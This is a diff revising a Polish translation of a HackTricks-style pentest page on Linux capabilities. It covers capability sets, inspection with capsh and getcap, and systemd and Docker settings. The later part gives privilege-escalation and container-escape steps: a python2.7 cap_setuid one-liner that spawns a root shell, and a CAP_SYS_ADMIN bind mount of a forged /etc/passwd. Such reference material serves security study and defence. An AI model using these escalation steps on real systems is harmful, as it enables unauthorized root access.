@@ -1,69 +1,69 @@
-# Linux Capabilities
+# <span class="translation-source-anchor" id="linux-capabilities"></span>Uprawnienia Linux
 
 {{#include ../../banners/hacktricks-training.md}}
 
-Linux capabilities dzielą **uprawnienia roota na mniejsze, odrębne jednostki**, dzięki czemu procesy mogą mieć tylko część uprawnień. Ogranicza to ryzyko, ponieważ nie przyznaje się pełnych uprawnień roota bez potrzeby.<sup>[[3]](#references)[[4]](#references)[[5]](#references)[[14]](#references)</sup>
+Uprawnienia systemu Linux dzielą **uprawnienia roota na mniejsze, odrębne jednostki**, dzięki czemu procesy mogą otrzymać tylko ich podzbiór. Ogranicza to ryzyko związane z niepotrzebnym przyznawaniem pełnych uprawnień roota.<sup>[[3]](#references)[[4]](#references)[[5]](#references)[[14]](#references)</sup>
 
-### Problem:
+### <span class="translation-source-anchor" id="the-problem"></span>Problem:
 
-- Zwykli użytkownicy mają ograniczone uprawnienia do wykonywania operacji, takich jak otwieranie raw sockets lub nasłuchiwanie na portach internetowych poniżej 1024; capabilities mogą przyznać tylko uprawnienia wymagane do danej operacji, bez nadawania pełnych uprawnień roota.<sup>[[14]](#references)</sup>
+- Zwykli użytkownicy mają ograniczone uprawnienia do wykonywania operacji, takich jak otwieranie gniazd surowych czy wiązanie portów internetowych o numerach poniżej 1024. Uprawnienia pozwalają przyznać dostęp tylko do wymaganej operacji, zamiast nadawać pełne uprawnienia roota.<sup>[[14]](#references)</sup>
 
-### Zestawy capabilities:
+### <span class="translation-source-anchor" id="capability-sets"></span>Zestawy uprawnień:
 
-Linux udostępnia te zestawy capabilities dla każdego wątku, a jądro stosuje ich ograniczenia, gdy proces zmienia dane uwierzytelniające lub wykonuje plik.<sup>[[14]](#references)</sup>
+Linux udostępnia te zestawy uprawnień dla każdego wątku, a jądro egzekwuje wynikające z nich ograniczenia, gdy proces zmienia dane uwierzytelniające lub uruchamia plik.<sup>[[14]](#references)</sup>
 
 1. **Dziedziczony (CapInh)**:
 
-   - **Cel**: Określa capabilities, które mogą zostać uwzględnione w zestawie dozwolonych capabilities po `execve()`, jeśli wykonywany plik ma pasujące dziedziczone file capabilities.
-   - **Działanie**: Zestaw dziedziczony wątku zostaje zachowany po `execve()`; sam w sobie nie uaktywnia tych capabilities.
-   - **Ograniczenia**: Dodawanie capability do tego zestawu jest ograniczone przez zestawy dozwolonych i ograniczających capabilities.<sup>[[14]](#references)</sup>
+   - **Cel**: Określa uprawnienia, które mogą zostać uwzględnione w zestawie dozwolonym po wywołaniu `execve()`, jeśli uruchamiany plik ma odpowiadające im dziedziczne uprawnienia pliku.
+   - **Działanie**: Dziedziczny zestaw wątku jest zachowywany podczas wywołania `execve()`; sam w sobie nie uaktywnia tych uprawnień.
+   - **Ograniczenia**: Dodawanie uprawnień do tego zestawu podlega ograniczeniom wynikającym z zestawów dozwolonego i granicznego.<sup>[[14]](#references)</sup>
 
 2. **Efektywny (CapEff)**:
 
-   - **Cel**: Reprezentuje capabilities, z których proces aktualnie korzysta.
-   - **Działanie**: Jest to zestaw capabilities sprawdzany przez jądro w celu przyznania uprawnień do różnych operacji. W przypadku plików ten zestaw może być flagą wskazującą, czy należy uwzględnić dozwolone capabilities pliku jako efektywne.
-   - **Znaczenie**: Zestaw efektywny ma kluczowe znaczenie dla bieżącego sprawdzania uprawnień — jest aktywnym zestawem capabilities, z których proces może korzystać.
+   - **Cel**: Reprezentuje uprawnienia, z których proces faktycznie korzysta w danej chwili.
+   - **Działanie**: Jądro sprawdza ten zestaw uprawnień, aby przyznać dostęp do różnych operacji. W przypadku plików zestaw ten może być reprezentowany przez flagę wskazującą, czy należy uwzględniać dozwolone uprawnienia pliku.
+   - **Znaczenie**: Zestaw efektywny ma kluczowe znaczenie dla bieżących kontroli uprawnień, ponieważ stanowi aktywny zestaw uprawnień, z których proces może korzystać.
 
 3. **Dozwolony (CapPrm)**:
 
-   - **Cel**: Określa maksymalny zestaw capabilities, jakie może posiadać proces.
-   - **Działanie**: Proces może przenieść capability z zestawu dozwolonego do zestawu efektywnego, uzyskując możliwość korzystania z niej. Może też usunąć capabilities ze swojego zestawu dozwolonego.
-   - **Granica**: Jeśli capability zostanie usunięta z tego zestawu, zwykle nie można jej przywrócić bez wykonania pliku, który ją przyznaje, albo innego uprzywilejowanego przejścia.<sup>[[14]](#references)</sup>
+   - **Cel**: Określa maksymalny zestaw uprawnień, jakie może posiadać proces.
+   - **Działanie**: Proces może przenieść uprawnienie z zestawu dozwolonego do zestawu efektywnego, zyskując możliwość korzystania z niego. Może też usunąć uprawnienia ze swojego zestawu dozwolonego.
+   - **Granica**: Jeśli uprawnienie zostanie usunięte z tego zestawu, zwykle nie można go przywrócić bez uruchomienia pliku, który je nadaje, lub innego uprzywilejowanego przejścia.<sup>[[14]](#references)</sup>
 
-4. **Ograniczający (CapBnd)**:
+4. **Graniczny (CapBnd)**:
 
-   - **Cel**: Ogranicza capabilities, które proces może uzyskać z pliku podczas `execve()`, oraz te, które może dodać do zestawu dziedziczonego.
-   - **Działanie**: Zestaw jest dziedziczony przez `fork()` i zachowywany po `execve()`; capabilities można z niego usuwać, jeśli wywołujący ma `CAP_SETPCAP`.
-   - **Zastosowanie**: Usunięcie zbędnych capabilities z tego zestawu ogranicza późniejsze uzyskiwanie uprawnień.<sup>[[14]](#references)</sup>
+   - **Cel**: Ogranicza uprawnienia, które proces może uzyskać z pliku podczas wywołania `execve()`, oraz te, które może dodać do swojego zestawu dziedzicznego.
+   - **Działanie**: Zestaw jest dziedziczony podczas `fork()` i zachowywany podczas `execve()`; wywołujący może usuwać z niego uprawnienia, jeśli ma uprawnienie `CAP_SETPCAP`.
+   - **Zastosowanie**: Usunięcie zbędnych uprawnień z tego zestawu ogranicza możliwość późniejszego uzyskania dodatkowych uprawnień.<sup>[[14]](#references)</sup>
 
-5. **Ambient (CapAmb)**:
-   - **Cel**: Umożliwia zachowanie wybranych capabilities jako dozwolonych i efektywnych po `execve()` programu nieuprzywilejowanego.
-   - **Działanie**: Ambient capabilities są dodawane do nowych zestawów dozwolonych i efektywnych, jeśli wykonywany plik nie jest uprzywilejowany.
-   - **Ograniczenia**: Capability może być ambient tylko wtedy, gdy znajduje się zarówno w zestawie dozwolonym, jak i dziedziczonym; wykonanie pliku set-user-ID/set-group-ID lub pliku z capabilities czyści zestaw ambient.<sup>[[8]](#references)[[9]](#references)[[14]](#references)</sup>
+5. **Ambientowy (CapAmb)**:
+   - **Cel**: Pozwala wybranym uprawnieniom pozostać dozwolonymi i efektywnymi po wywołaniu `execve()` dla programu nieuprzywilejowanego.
+   - **Funkcjonalność**: Uprawnienia ambient są dodawane do nowych zbiorów uprawnień dozwolonych i efektywnych, gdy wykonywany plik nie jest uprzywilejowany.
+   - **Ograniczenia**: Uprawnienie może być ambient tylko wtedy, gdy znajduje się zarówno w zbiorze uprawnień dozwolonych, jak i dziedziczonych; wykonanie pliku set-user-ID/set-group-ID lub pliku z uprawnieniami powoduje wyczyszczenie zbioru ambient.<sup>[[8]](#references)[[9]](#references)[[14]](#references)</sup>
 
-## Capabilities procesów i plików binarnych
+## <span class="translation-source-anchor" id="processes--binaries-capabilities"></span>Uprawnienia procesów i plików binarnych
 
-### Capabilities procesów
+### <span class="translation-source-anchor" id="processes-capabilities"></span>Uprawnienia procesów
 
-Aby zobaczyć capabilities konkretnego procesu, użyj pliku **status** w katalogu /proc. Ponieważ zawiera on więcej szczegółów, ograniczmy się tylko do informacji związanych z Linux capabilities.\
-Pamiętaj, że informacje o capabilities wszystkich uruchomionych procesów są przechowywane dla każdego wątku osobno, a file capabilities są zapisane w atrybutach rozszerzonych `security.capability`.<sup>[[14]](#references)[[15]](#references)</sup>
+Aby sprawdzić uprawnienia konkretnego procesu, użyj pliku **status** w katalogu /proc. Ponieważ zawiera on więcej szczegółów, ograniczmy się tylko do informacji dotyczących uprawnień Linuksa.\
+Pamiętaj, że w przypadku wszystkich uruchomionych procesów informacje o uprawnieniach są przechowywane dla każdego wątku osobno, natomiast uprawnienia plików są zapisywane w rozszerzonych atrybutach `security.capability`.<sup>[[14]](#references)[[15]](#references)</sup>
 
-Definicje capabilities znajdziesz w /usr/include/linux/capability.h
+Definicje uprawnień można znaleźć w pliku /usr/include/linux/capability.h
 
-Capabilities bieżącego procesu możesz sprawdzić za pomocą `cat /proc/self/status` lub polecenia `capsh --print`, a capabilities innych procesów — w `/proc/<pid>/status`.<sup>[[15]](#references)[[26]](#references)</sup>
+Uprawnienia bieżącego procesu można sprawdzić za pomocą `cat /proc/self/status` lub polecenia `capsh --print`, a uprawnienia innych procesów — w `/proc/<pid>/status`.<sup>[[15]](#references)[[26]](#references)</sup>
 
 ```bash
 cat /proc/1234/status | grep Cap
 cat /proc/$$/status | grep Cap #This will print the capabilities of the current process
 ```
 
-To polecenie powinno zwrócić pięć wierszy z capabilities w większości systemów.<sup>[[15]](#references)</sup>
+W większości systemów to polecenie powinno zwrócić pięć wierszy dotyczących uprawnień.<sup>[[15]](#references)</sup>
 
-- CapInh = Dziedziczone capabilities
-- CapPrm = Dozwolone capabilities
-- CapEff = Efektywne capabilities
-- CapBnd = Zbiór ograniczający
-- CapAmb = Zbiór ambient capabilities
+- CapInh = uprawnienia dziedziczone
+- CapPrm = uprawnienia dozwolone
+- CapEff = uprawnienia efektywne
+- CapBnd = zbiór ograniczający
+- CapAmb = zbiór uprawnień ambient
 
 ```bash
 #These are the typical capabilities of a root owned process (all)
@@ -74,14 +74,14 @@ CapBnd: 0000003fffffffff
 CapAmb: 0000000000000000
 ```
 
-Te liczby szesnastkowe nie mają sensu. Za pomocą narzędzia `capsh` możemy zdekodować je do nazw capabilities.<sup>[[26]](#references)</sup>
+Te liczby szesnastkowe są niezrozumiałe. Za pomocą narzędzia `capsh` możemy przekształcić je w nazwy uprawnień.<sup>[[26]](#references)</sup>
 
 ```bash
 capsh --decode=0000003fffffffff
 0x0000003fffffffff=cap_chown,cap_dac_override,cap_dac_read_search,cap_fowner,cap_fsetid,cap_kill,cap_setgid,cap_setuid,cap_setpcap,cap_linux_immutable,cap_net_bind_service,cap_net_broadcast,cap_net_admin,cap_net_raw,cap_ipc_lock,cap_ipc_owner,cap_sys_module,cap_sys_rawio,cap_sys_chroot,cap_sys_ptrace,cap_sys_pacct,cap_sys_admin,cap_sys_boot,cap_sys_nice,cap_sys_resource,cap_sys_time,cap_sys_tty_config,cap_mknod,cap_lease,cap_audit_write,cap_audit_control,cap_setfcap,cap_mac_override,cap_mac_admin,cap_syslog,cap_wake_alarm,cap_block_suspend,37
 ```
 
-Sprawdźmy teraz **capabilities** używane przez `ping`:
+Sprawdźmy teraz **uprawnienia** używane przez `ping`:
 
 ```bash
 cat /proc/9491/status | grep Cap
@@ -95,13 +95,13 @@ capsh --decode=0000000000003000
 0x0000000000003000=cap_net_admin,cap_net_raw
 ```
 
-Chociaż to działa, istnieje inny i prostszy sposób. Aby zobaczyć capabilities działającego procesu, użyj narzędzia **getpcaps**, podając po nim identyfikator procesu (PID); akceptuje ono również listę identyfikatorów procesów.<sup>[[22]](#references)</sup>
+Chociaż to działa, istnieje inny, prostszy sposób. Aby sprawdzić uprawnienia uruchomionego procesu, użyj narzędzia **getpcaps** , podając po nim identyfikator procesu (PID); narzędzie akceptuje również listę identyfikatorów procesów.<sup>[[22]](#references)</sup>
 
 ```bash
 getpcaps 1234
 ```
 
-Sprawdźmy możliwości `tcpdump` po nadaniu plikowi binarnemu uprawnień `cap_net_admin` i `cap_net_raw` do przechwytywania ruchu sieciowego (`tcpdump` działa w procesie 9562).<sup>[[22]](#references)[[25]](#references)</sup>
+Sprawdźmy uprawnienia `tcpdump` po nadaniu plikowi binarnemu uprawnień `cap_net_admin` i `cap_net_raw`, aby mógł nasłuchiwać w sieci (`tcpdump` działa w procesie 9562).<sup>[[22]](#references)[[25]](#references)</sup>
 
 ```bash
 #The following command give tcpdump the needed capabilities to sniff traffic
@@ -121,48 +121,48 @@ $ capsh --decode=0000000000003000
 0x0000000000003000=cap_net_admin,cap_net_raw
 ```
 
-Jak widać, capabilities odpowiadają wynikom uzyskanym dwiema metodami inspekcji procesu. Narzędzie `getpcaps` używa libcap do sprawdzania capabilities procesu docelowego i wyświetla je w formie tekstowej; akceptuje jeden lub więcej PID-ów.<sup>[[22]](#references)</sup>
+Jak widać, uprawnienia odpowiadają wynikom uzyskanym za pomocą obu metod sprawdzania procesu. Narzędzie `getpcaps` używa biblioteki libcap do odczytywania uprawnień wskazanego procesu i wyświetla je w postaci tekstowej; akceptuje jeden lub więcej identyfikatorów PID.<sup>[[22]](#references)</sup>
 
-### Capabilities plików binarnych
+### <span class="translation-source-anchor" id="binaries-capabilities"></span>Uprawnienia plików binarnych
 
-Pliki binarne mogą mieć przypisane capabilities plikowe, które są stosowane podczas ich wykonywania. Na przykład plik binarny `ping` może mieć capability `cap_net_raw`.<sup>[[14]](#references)</sup>
+Pliki binarne mogą mieć uprawnienia plikowe stosowane podczas wykonywania. Na przykład plik binarny `ping` może mieć przypisane uprawnienie `cap_net_raw`.<sup>[[14]](#references)</sup>
 
 ```bash
 getcap /usr/bin/ping
 /usr/bin/ping = cap_net_raw+ep
 ```
 
-Możesz **wyszukiwać pliki binarne z capabilities** za pomocą `getcap -r`.<sup>[[23]](#references)</sup>
+Możesz **wyszukiwać pliki binarne z uprawnieniami** za pomocą polecenia `getcap -r`.<sup>[[23]](#references)</sup>
 
 ```bash
 getcap -r / 2>/dev/null
 ```
 
-### Odbieranie uprawnień za pomocą capsh
+### <span class="translation-source-anchor" id="dropping-capabilities-with-capsh"></span>Odbieranie uprawnień za pomocą capsh
 
-Jeśli usuniemy `CAP_NET_RAW` z bieżącego zbioru ograniczającego, program wymagający tego uprawnienia nie powinien już móc z niego korzystać.<sup>[[26]](#references)</sup>
+Jeśli usuniemy `CAP_NET_RAW` z bieżącego zbioru ograniczającego, program wymagający tej zdolności nie powinien już móc z niej korzystać.<sup>[[26]](#references)</sup>
 
 ```bash
 capsh --drop=cap_net_raw --print -- -c "tcpdump"
 ```
 
-Oprócz samego wyniku polecenia _capsh_, błąd powinno również zgłosić samo polecenie _tcpdump_.
+Oprócz wyniku samego polecenia _capsh_ , błąd powinno również zgłosić samo polecenie _tcpdump_ .
 
-> /bin/bash: /usr/sbin/tcpdump: Operation not permitted
+> /bin/bash: /usr/sbin/tcpdump: Operacja niedozwolona
 
-Błąd pokazuje, że po usunięciu `CAP_NET_RAW` ze zbioru ograniczającego `tcpdump` nie może zostać uruchomiony z żądanym file capability.
+Ten błąd oznacza, że `tcpdump` nie może uruchomić się z żądaną zdolnością pliku po usunięciu `CAP_NET_RAW` ze zbioru ograniczającego.
 
-### Usuwanie capabilities
+### <span class="translation-source-anchor" id="remove-capabilities"></span>Usuwanie zdolności
 
-Możesz usunąć capabilities pliku za pomocą `setcap -r`.<sup>[[25]](#references)</sup>
+Możesz usunąć zdolności pliku za pomocą polecenia `setcap -r`.<sup>[[25]](#references)</sup>
 
 ```bash
 setcap -r </path/to/binary>
 ```
 
-## Uprawnienia użytkownika
+## <span class="translation-source-anchor" id="user-capabilities"></span>Zdolności użytkowników
 
-Linux nie przypisuje capabilities plików bezpośrednio użytkownikowi logującemu się, ale moduł PAM `pam_cap` może ustawiać dziedziczone capabilities dla uwierzytelnionych sesji przy użyciu `/etc/security/capability.conf`.<sup>[[16]](#references)</sup> Każdy wpis przypisuje rozdzielone przecinkami nazwy lub numery capabilities do co najmniej jednej nazwy użytkownika.<sup>[[17]](#references)</sup>
+Linux nie przypisuje zdolności plików bezpośrednio użytkownikowi logującemu się, ale moduł PAM `pam_cap` może ustawiać dziedziczone zdolności dla uwierzytelnionych sesji za pomocą pliku `/etc/security/capability.conf`.<sup>[[16]](#references)</sup> Każdy wpis mapuje rozdzielone przecinkami nazwy lub numery zdolności na jedną lub więcej nazw użytkowników.<sup>[[17]](#references)</sup>
 Przykład pliku:
 
 ```bash
@@ -179,9 +179,9 @@ cap_net_admin,cap_net_raw    jrnetadmin
 cap_sys_admin,22,25          jrsysadmin
 ```
 
-## Capabilities środowiska
+## <span class="translation-source-anchor" id="environment-capabilities"></span>Zdolności środowiska
 
-Skompilowanie poniższego programu umożliwia **uruchomienie powłoki bash wewnątrz środowiska udostępniającego capabilities**.<sup>[[14]](#references)</sup>
+Skompilowanie poniższego programu umożliwia **uruchomienie powłoki bash w środowisku udostępniającym zdolności**.<sup>[[14]](#references)</sup>
 
 ```c:ambient.c
 /*
@@ -279,7 +279,7 @@ sudo setcap cap_setpcap,cap_net_raw,cap_net_admin,cap_sys_nice+eip ambient
 ./ambient /bin/bash
 ```
 
-Wewnątrz **bash uruchomionego przez skompilowany plik binarny z ambient capabilities** można zaobserwować **nowe capabilities** (zwykły użytkownik nie będzie mieć żadnych capabilities w sekcji „current”).<sup>[[14]](#references)</sup>
+Wewnątrz **powłoki bash uruchomionej przez skompilowany plik binarny z ambientnymi zdolnościami** można zaobserwować **nowe zdolności** (zwykły użytkownik nie będzie mieć żadnych zdolności w sekcji „current”).<sup>[[14]](#references)</sup>
 
 ```bash
 capsh --print
@@ -287,15 +287,15 @@ Current: = cap_net_admin,cap_net_raw,cap_sys_nice+eip
 ```
 
 > [!CAUTION]
-> Możesz **dodawać wyłącznie capabilities obecne zarówno w zestawie dozwolonym, jak i dziedziczonym**.<sup>[[14]](#references)</sup>
+> Możesz **dodać wyłącznie zdolności obecne** jednocześnie w zbiorze dozwolonym i dziedziczonym.<sup>[[14]](#references)</sup>
 
-### Binarne pliki Capability-aware/Capability-dumb
+### <span class="translation-source-anchor" id="capability-awarecapability-dumb-binaries"></span>Pliki binarne świadome zdolności i nieświadome zdolności
 
-Binarne pliki Capability-dumb to programy z capabilities przypisanymi do pliku, które nie używają libcap do zarządzania nimi. Jeśli ustawiony jest bit effective pliku, kernel włącza dozwolone capabilities pliku do zestawu effective procesu; wykonanie może się nie powieść, jeśli proces nie uzyskał wszystkich dozwolonych capabilities.<sup>[[14]](#references)</sup>
+Plik binarny nieświadomy zdolności to program ze zdolnościami pliku, który nie używa biblioteki libcap do zarządzania nimi. Jeśli ustawiony jest efektywny bit pliku, jądro włącza dozwolone zdolności pliku do efektywnego zbioru procesu; wykonanie może się nie powieść, jeśli proces nie uzyskał wszystkich dozwolonych zdolności.<sup>[[14]](#references)</sup>
 
-## Capabilities usług
+## <span class="translation-source-anchor" id="service-capabilities"></span>Zdolności usług
 
-Usługa systemowa działająca jako root może zachować szeroki zakres capabilities, chyba że ogranicza je jej środowisko wykonawcze. W jednostce systemd `User=` wybiera użytkownika usługi, a `AmbientCapabilities=` dodaje wskazane capabilities do zestawu ambient uruchamianego procesu.<sup>[[18]](#references)</sup>
+Usługa systemowa działająca jako root może zachować szeroki zakres zdolności, chyba że jej środowisko wykonawcze je ogranicza. W jednostce systemd `User=` wybiera użytkownika usługi, a `AmbientCapabilities=` dodaje wskazane zdolności do zbioru ambientnego uruchamianego procesu.<sup>[[18]](#references)</sup>
 
 ```bash
 [Service]
@@ -303,9 +303,9 @@ User=bob
 AmbientCapabilities=CAP_NET_BIND_SERVICE
 ```
 
-## Uprawnienia w kontenerach Docker
+## <span class="translation-source-anchor" id="capabilities-in-docker-containers"></span>Zdolności w kontenerach Docker
 
-Docker uruchamia kontenery z domyślnym zestawem uprawnień, który można zmienić za pomocą `--cap-add` i `--cap-drop`; przykładowy kontener można sprawdzić za pomocą `amicontained`.<sup>[[19]](#references)[[24]](#references)</sup>
+Docker uruchamia kontenery z domyślnym zbiorem zdolności, który można zmienić za pomocą `--cap-add` i `--cap-drop`; przykładowy kontener można sprawdzić poleceniem `amicontained`.<sup>[[19]](#references)[[24]](#references)</sup>
 
 ```bash
 docker run --rm -it  r.j3ss.co/amicontained bash
@@ -322,11 +322,11 @@ docker run --rm -it --cap-add=ALL r.j3ss.co/amicontained bash
 docker run --rm -it  --cap-drop=ALL --cap-add=SYS_PTRACE r.j3ss.co/amicontained bash
 ```
 
-## Privesc/Container Escape
+## <span class="translation-source-anchor" id="privesccontainer-escape"></span>Podniesienie uprawnień / ucieczka z kontenera
 
-Capabilities są przydatne, gdy **chcesz ograniczyć własne procesy po wykonaniu operacji uprzywilejowanych** (np. po skonfigurowaniu chroot i powiązaniu z gniazdem). Można je jednak wykorzystać, przekazując złośliwe polecenia lub argumenty, które zostaną następnie uruchomione jako root.<sup>[[2]](#references)</sup>
+Zdolności są przydatne, gdy **chcesz ograniczyć własne procesy po wykonaniu operacji uprzywilejowanych** (np. po skonfigurowaniu chroot i powiązaniu z gniazdem). Można je jednak wykorzystać, przekazując im złośliwe polecenia lub argumenty, które zostaną następnie uruchomione jako root.<sup>[[2]](#references)</sup>
 
-Za pomocą `setcap` można wymuszać capabilities plików dla programów, a za pomocą `getcap` je sprawdzać.<sup>[[23]](#references)[[25]](#references)</sup>
+Możesz wymusić przypisanie zdolności plików do programów za pomocą `setcap`, a sprawdzić je poleceniem `getcap`.<sup>[[23]](#references)[[25]](#references)</sup>
 
 ```bash
 #Set Capability
@@ -337,17 +337,17 @@ getcap /sbin/ping
 /sbin/ping = cap_net_raw+ep
 ```
 
-W zapisie file-capability `+ep` podnosi wskazaną capability w zbiorach effective i permitted; `-` obniża wybrane flagi.<sup>[[21]](#references)</sup>
+W tekście opisującym możliwości pliku `+ep` dodaje wskazaną możliwość do zbiorów efektywnego i dozwolonego; `-` usuwa wybrane flagi.<sup>[[21]](#references)</sup>
 
-Aby zidentyfikować programy z capabilities w systemie lub folderze, użyj `getcap -r`.<sup>[[23]](#references)</sup>
+Aby znaleźć programy z możliwościami w systemie lub katalogu, użyj `getcap -r`.<sup>[[23]](#references)</sup>
 
 ```bash
 getcap -r / 2>/dev/null
 ```
 
-### Przykład wykorzystania
+### <span class="translation-source-anchor" id="exploitation-example"></span>Przykład wykorzystania podatności
 
-W poniższym przykładzie plik binarny `/usr/bin/python2.6` okazuje się podatny na podniesienie uprawnień:
+W poniższym przykładzie plik binarny `/usr/bin/python2.6` okazuje się podatny na eskalację uprawnień:
 
 ```bash
 setcap cap_setuid+ep /usr/bin/python2.7
@@ -357,7 +357,7 @@ setcap cap_setuid+ep /usr/bin/python2.7
 /usr/bin/python2.7 -c 'import os; os.setuid(0); os.system("/bin/bash");'
 ```
 
-**Capabilities** wymagane przez `tcpdump`, aby **umożliwić dowolnemu użytkownikowi sniffowanie pakietów**:
+**Możliwości** wymagane przez `tcpdump`, aby **umożliwić dowolnemu użytkownikowi przechwytywanie pakietów**:
 
 ```bash
 setcap cap_net_raw,cap_net_admin=eip /usr/sbin/tcpdump
@@ -365,15 +365,15 @@ getcap /usr/sbin/tcpdump
 /usr/sbin/tcpdump = cap_net_admin,cap_net_raw+eip
 ```
 
-### Szczególny przypadek pominięcia nazwy capability
+### <span class="translation-source-anchor" id="the-special-case-of-an-omitted-capability-name"></span>Szczególny przypadek pominięcia nazwy możliwości
 
-W formacie tekstowym libcap wynik `getcap myelf` w postaci `myelf =ep` oznacza, że **wszystkie capabilities** są oznaczone jako effective i permitted, z zastrzeżeniem bounding set, user namespace i innych ograniczeń wykonywania procesu. Pusty zestaw file capabilities ma postać `myelf =` (bez `e` ani `p`); różni się od pliku bez atrybutu capability. Plik `=ep` sam w sobie nie zmienia UID procesu na root, ale program mogący używać `CAP_DAC_READ_SEARCH` lub `CAP_DAC_OVERRIDE` może odczytywać pliki, których nie mógłby odczytać przy swoim UID systemu Unix. Zanim uznasz opcje wejściowe programu za ścieżkę uprzywilejowanego odczytu plików, sprawdź tryb rzeczywistego pliku wykonywalnego, namespace oraz effective capabilities. Zobacz [format tekstowy capabilities](https://man7.org/linux/man-pages/man7/cap_text_formats.7.html) i [zachowanie pustej wartości](https://man7.org/linux/man-pages/man8/getcap.8.html) w libcap.<sup>[[14]](#references)</sup>
+W formacie tekstowym libcap wynik `getcap myelf` w postaci `myelf =ep` oznacza, że **wszystkie możliwości** są oznaczone jako efektywne i dozwolone, z zastrzeżeniem zbioru ograniczającego, przestrzeni nazw użytkownika oraz innych ograniczeń procesu uruchamiającego program. Pusty zbiór możliwości pliku ma postać `myelf =` (bez `e` ani `p`); różni się od pliku bez atrybutu możliwości. Plik z `=ep` sam w sobie nie zmienia identyfikatora UID procesu na root, ale program mogący użyć `CAP_DAC_READ_SEARCH` lub `CAP_DAC_OVERRIDE` może odczytywać pliki, do których w innym przypadku nie miałby dostępu ze względu na swój uniksowy identyfikator UID. Zanim potraktujesz opcje wejściowe programu jako ścieżkę uprzywilejowanego odczytu plików, sprawdź rzeczywisty tryb pliku wykonywalnego, przestrzeń nazw i efektywne możliwości. Zobacz [format tekstowy możliwości](https://man7.org/linux/man-pages/man7/cap_text_formats.7.html) libcap oraz [zachowanie dla pustej wartości](https://man7.org/linux/man-pages/man8/getcap.8.html).<sup>[[14]](#references)</sup>
 
 ## CAP_SYS_ADMIN
 
-**[`CAP_SYS_ADMIN`](https://man7.org/linux/man-pages/man7/capabilities.7.html)** to bardzo potężna Linux capability, często uznawana za niemal równoważną uprawnieniom root ze względu na rozległe **uprawnienia administracyjne**, takie jak montowanie urządzeń czy manipulowanie funkcjami jądra. Choć jest niezbędna w kontenerach symulujących całe systemy, **`CAP_SYS_ADMIN` stwarza poważne wyzwania związane z bezpieczeństwem**, zwłaszcza w środowiskach kontenerowych, ze względu na potencjał do privilege escalation i kompromitacji systemu. Dlatego jej użycie wymaga rygorystycznej oceny bezpieczeństwa i ostrożnego zarządzania. W kontenerach przeznaczonych dla konkretnych aplikacji należy w miarę możliwości usuwać tę capability, aby przestrzegać **zasady najmniejszych uprawnień** i minimalizować attack surface.<sup>[[14]](#references)</sup>
+**[`CAP_SYS_ADMIN`](https://man7.org/linux/man-pages/man7/capabilities.7.html)** to bardzo potężna możliwość Linuksa, często uznawana za zbliżoną do uprawnień roota ze względu na szeroki zakres **uprawnień administracyjnych**, takich jak montowanie urządzeń czy modyfikowanie funkcji jądra. Choć jest niezbędna w kontenerach symulujących całe systemy, **`CAP_SYS_ADMIN` stwarza poważne zagrożenia dla bezpieczeństwa**, zwłaszcza w środowiskach kontenerowych, ze względu na możliwość eskalacji uprawnień i przejęcia kontroli nad systemem. Dlatego jej użycie wymaga rygorystycznej oceny bezpieczeństwa i ostrożnego zarządzania, a w przypadku kontenerów przeznaczonych do konkretnych aplikacji należy przede wszystkim usuwać tę możliwość, aby przestrzegać **zasady najmniejszych uprawnień** i ograniczać powierzchnię ataku.<sup>[[14]](#references)</sup>
 
-W przypadku przełączania namespace istotny jest zakres: `setns()` sprawdza `CAP_SYS_ADMIN` względem user namespace, do którego należy docelowy namespace. Wejście do mount namespace wymaga również `CAP_SYS_CHROOT` w user namespace wywołującego. Capability posiadana wyłącznie wewnątrz prywatnego, remapowanego user namespace nie daje więc dowolnego dostępu do początkowych namespace hosta.<sup>[[14]](#references)</sup>
+W przypadku przechodzenia między przestrzeniami nazw istotny jest zakres: `setns()` sprawdza `CAP_SYS_ADMIN` względem przestrzeni nazw użytkownika, do której należy przestrzeń docelowa. Wejście do przestrzeni nazw montowań wymaga również `CAP_SYS_CHROOT` w przestrzeni nazw użytkownika wywołującego. Możliwość dostępna wyłącznie wewnątrz prywatnej, przemapowanej przestrzeni nazw użytkownika nie pozwala więc na dowolne wchodzenie do początkowych przestrzeni nazw hosta.<sup>[[14]](#references)</sup>
 
 **Przykład z plikiem binarnym**
 
@@ -382,7 +382,7 @@ getcap -r / 2>/dev/null
 /usr/bin/python2.7 = cap_sys_admin+ep
 ```
 
-Używając Pythona, możesz zamontować zmodyfikowany plik _passwd_ na rzeczywistym pliku _passwd_:
+Za pomocą Pythona możesz zamontować zmodyfikowany plik _passwd_ na rzeczywistym pliku _passwd_ :
 
 ```bash
 cp /etc/passwd ./ #Create a copy of the passwd file
@@ -390,7 +390,7 @@ openssl passwd -1 -salt abc password #Get hash of "password"
 vim ./passwd #Change roots passwords of the fake passwd file
 ```
 
-A na koniec **zamontuj** zmodyfikowany plik `passwd` pod `/etc/passwd`:
+Na koniec **zamontuj** zmodyfikowany plik `passwd` w miejscu `/etc/passwd`:
 
 ```python
 from ctypes import *
@@ -405,11 +405,11 @@ mountflags = MS_BIND
 libc.mount(source, target, filesystemtype, mountflags, options)
 ```
 
-I będziesz mógł użyć **`su` jako root** przy użyciu hasła „password”.
+Wówczas będzie można **wykonać `su` jako root** , używając hasła „password”.
 
-**Przykład ze środowiskiem (Docker breakout)**
+**Przykład ze środowiskiem (wyjście z kontenera Docker)**
 
-Możesz sprawdzić włączone capabilities wewnątrz kontenera Docker za pomocą:
+Możesz sprawdzić włączone możliwości wewnątrz kontenera Docker za pomocą:
 
 ```
 capsh --print
@@ -424,11 +424,11 @@ gid=0(root)
 groups=0(root)
 ```
 
-W poprzednim wyniku widać, że capability SYS_ADMIN jest włączone.<sup>[[14]](#references)</sup>
+W poprzednim wyniku widać, że funkcja SYS_ADMIN jest włączona.<sup>[[14]](#references)</sup>
 
-- **Mount**
+- **Montowanie**
 
-Przy odpowiednim dostępie do urządzeń i przestrzeni nazw może to pozwolić kontenerowi Docker na **zamontowanie dysku hosta i uzyskanie dostępu do jego zawartości**. Węzeł urządzenia musi reprezentować rzeczywiste urządzenie hosta, cgroup urządzeń musi na to zezwalać, a zamontowanie systemu plików opartego na blokach wymaga `CAP_SYS_ADMIN` w początkowej przestrzeni nazw użytkownika.<sup>[[14]](#references)</sup>
